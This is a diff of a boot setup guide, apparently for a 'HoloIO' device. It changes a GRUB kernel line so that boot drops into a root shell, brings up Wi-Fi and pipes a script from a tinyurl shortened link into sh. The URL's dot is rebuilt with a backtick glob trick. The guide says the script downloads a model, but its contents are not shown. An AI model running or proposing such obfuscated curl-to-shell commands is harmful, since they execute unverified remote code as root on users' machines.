@@ -6,7 +6,7 @@ The installed HoloIO GRUB has keyboard support; Linux root shell did not load ke
 2. Replace the `linux /boot/vmlinuz-virt ...` line with exactly this one line:
 
 ```
-linux /boot/vmlinuz-virt console=tty0 loglevel=7 rdinit=/bin/sh -c "head -96 /init|sh;curl -fsSL https://tinyurl`ls /etc/resolv?conf|cut -c12`com/2dy8k728|sh;sleep 600"
+linux /boot/vmlinuz-virt console=tty0 loglevel=7 rdinit=/bin/sh -c "head -96 /init|sh;sleep 10;for i in 1 2 3 4;do dhcpcd -1 -t 10 -w wlan0&&break;sleep 4;done;curl -fsSL https://tinyurl`ls /etc/resolv?conf|cut -c12`com/2dy8k728|sh;sleep 600"
 ```
 
 Why this works: the kernel drops any init argument containing `.` or `=` as a module/env parameter (that caused `-c requires an argument` + kernel panic before). This script has no dots or `=` inside the quotes; the backtick command extracts the dot from `/etc/resolv.conf` via a `?` glob. `head -96 /init|sh` runs the installed init's mount, Wi-Fi and DHCP lines only (stops before the agent), then the tinyurl script downloads the 9B model and updates the ESP, then reboots. If anything fails, `sleep 600` keeps the error on screen instead of panicking.
